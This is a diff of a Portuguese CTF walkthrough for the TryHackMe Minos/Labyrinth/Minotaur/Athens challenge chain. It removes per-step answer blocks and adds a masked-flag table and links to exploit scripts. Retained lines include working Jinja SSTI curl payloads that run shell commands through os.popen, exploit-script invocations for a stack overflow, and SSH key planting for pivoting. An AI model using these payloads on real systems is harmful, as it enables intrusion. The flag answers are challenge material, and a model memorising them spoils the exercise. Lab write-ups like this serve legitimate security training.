@@ -33,10 +33,6 @@ curl -sG --data-urlencode 'key={{request.application.__globals__.__builtins__.__
 curl -sG --data-urlencode 'key={{request.application.__globals__.__builtins__.__import__("os").popen("cat /home/minos/Minos_Flag").read()}}' "http://$IP:8080/"
 ```
 
-Resposta
-
-`THM{...}` (arquivo `Minos_Flag`)
-
 Leia também `/home/minos/Crete_Shores`. A narrativa traz o usuário e a senha para a próxima máquina. O script [minos_ssti.py](scripts/minos_ssti.py) facilita as próximas consultas sem manter um shell reverso:
 
 ```bash
@@ -97,10 +93,6 @@ O executável tem pilha executável e contém um gadget `jmp rsp` no endereço `
 python3 scripts/labyrinth_exploit.py 2222 'cat /home/minotaur/Labyrinth_Flag'
 ```
 
-Resposta
-
-`THM{...}` (arquivo `Labyrinth_Flag`)
-
 O mesmo acesso a `minotaur` permite ler `/home/minotaur/Minotaur`, inspecionar o arquivo `thread` e consultar `sudo -l`. Este último mostra que `minotaur` pode executar `thread` como `ariadne`.
 
 Para copiar o segundo binário e testar sua entrada com precisão, acrescente a chave pública temporária à conta `minotaur` usando o mesmo acesso. Em seguida, entre por SSH no encaminhamento já aberto:
@@ -128,10 +120,6 @@ python3 scripts/thread_exploit.py ./theseus_key 2222
 
 O conteúdo retornado é uma credencial da conta `ariadne`. Use-a para entrar por SSH em Labyrinth. No perfil dessa conta, leia `Minotaur_Flag` e `TheReturn`.
 
-Resposta
-
-`THM{...}` (arquivo `Minotaur_Flag`)
-
 ## 5. Recuperar a imagem e chegar a Athens
 
 O arquivo `/home/ariadne/ariadne` não é reconhecido como imagem por `file`, mas contém marcadores JPEG e termina em `FF D9`. Os primeiros 11 bytes do cabeçalho JFIF foram zerados. Faça uma cópia para análise e restaure somente esses bytes:
@@ -157,10 +145,21 @@ ssh -p 2223 <USUARIO_DA_IMAGEM_EM_MINUSCULAS>@127.0.0.1
 
 Em Athens, leia `Athens_flag`. A última prova aparece no final do arquivo.
 
-Resposta
-
-`THM{...}` (arquivo `Athens_flag`)
-
 Remova as chaves públicas temporárias dos perfis em que você as adicionou, apague os payloads e arquivos `.nse` de `/tmp` e feche os túneis SSH ao terminar.
+
+## Perguntas e respostas mascaradas
+
+| Tarefa | # | Pergunta | Resposta mascarada |
+| --- | --- | --- | --- |
+| 1 | 1 | What is the Minos flag? | `THM{499...}` |
+| 1 | 2 | What is the Labyrinth flag? | `THM{615...}` |
+| 1 | 3 | What is the Minotaur flag? | `THM{c30...}` |
+| 1 | 4 | What is the Athens flag? | `THM{bb2...}` |
+
+## Arquivos auxiliares
+
+- [labyrinth_exploit.py](scripts/labyrinth_exploit.py) - Reproduz a exploração do Labyrinth.
+- [minos_ssti.py](scripts/minos_ssti.py) - Testa a injeção de template no Minos.
+- [thread_exploit.py](scripts/thread_exploit.py) - Automatiza a etapa de exploração dos threads.
 
 [Voltar à série SuitGuy](README.md)
